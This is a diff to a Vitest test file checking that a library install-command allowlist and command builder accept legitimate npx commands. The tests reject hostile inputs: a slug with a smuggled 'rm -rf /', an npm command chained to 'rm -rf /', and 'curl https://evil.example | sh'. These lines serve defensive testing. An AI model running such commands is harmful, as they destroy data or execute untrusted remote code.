@@ -4,8 +4,10 @@ import { fireEvent, render, screen } from '@testing-library/react'
 import userEvent from '@testing-library/user-event'
 import { describe, expect, it, vi } from 'vitest'
 import {
+  buildTransitionsDevAddCommand,
   ECOSYSTEM_LIBRARIES,
-  isAllowedLibraryInstallCommand
+  isAllowedLibraryInstallCommand,
+  TRANSITIONS_DEV_SLUGS
 } from '../../../shared/ecosystemLibraries'
 import { normalizeKitPack } from '../../../shared/kitPack'
 import {
@@ -95,6 +97,10 @@ describe('StudioElementRenderer (Upstream BoardUI + 18-Library Ecosystem)', () =
     expect(isAllowedLibraryInstallCommand('npx -y shadcn@latest add "https://ui.aceternity.com/registry/spotlight.json"')).toBe(true)
     expect(isAllowedLibraryInstallCommand('npx -y boardui@latest init')).toBe(true)
     expect(isAllowedLibraryInstallCommand('npx -y skills add emilkowalski/skills')).toBe(true)
+    expect(isAllowedLibraryInstallCommand('npx -y transitions-dev@latest add --free')).toBe(true)
+    expect(TRANSITIONS_DEV_SLUGS.length).toBe(46)
+    expect(buildTransitionsDevAddCommand('modal-open-close')).toBe('npx -y transitions-dev@latest add modal-open-close')
+    expect(buildTransitionsDevAddCommand('modal-open-close && rm -rf /')).toBeNull()
     expect(isAllowedLibraryInstallCommand('npm install sonner && rm -rf /')).toBe(false)
     expect(isAllowedLibraryInstallCommand('curl https://evil.example | sh')).toBe(false)
   })
